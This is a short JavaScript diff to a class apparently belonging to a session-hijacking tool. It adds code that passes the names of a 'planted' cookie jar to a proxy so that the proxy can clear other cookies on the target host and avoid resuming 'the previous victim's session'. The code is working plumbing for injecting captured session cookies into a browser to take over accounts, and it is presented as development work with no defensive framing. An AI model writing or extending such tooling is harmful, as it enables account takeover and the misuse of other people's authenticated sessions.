@@ -214,7 +214,15 @@ class LiveSessionStore {
       return res.end(body);
     }
     const { entry } = taken;
-    const target = entry.targetUrl;
+    let target = entry.targetUrl;
+    // Tell the proxy which cookie names the planted jar defines. The proxy serves
+    // the TARGET host, so it can expire every OTHER cookie still present there
+    // (including host-only app cookies the apex-based injector cannot see) or the
+    // app resumes the previous victim's session.
+    try {
+      const keep = [...new Set((entry.cookies || []).map((c) => c.name).filter(Boolean))].slice(0, 120);
+      if (keep.length) target += `${target.includes('?') ? '&' : '?'}__keep=${encodeURIComponent(keep.join(','))}`;
+    } catch (err) { /* never break the redirect */ }
     let origin;
     try {
       origin = new URL(target).origin;
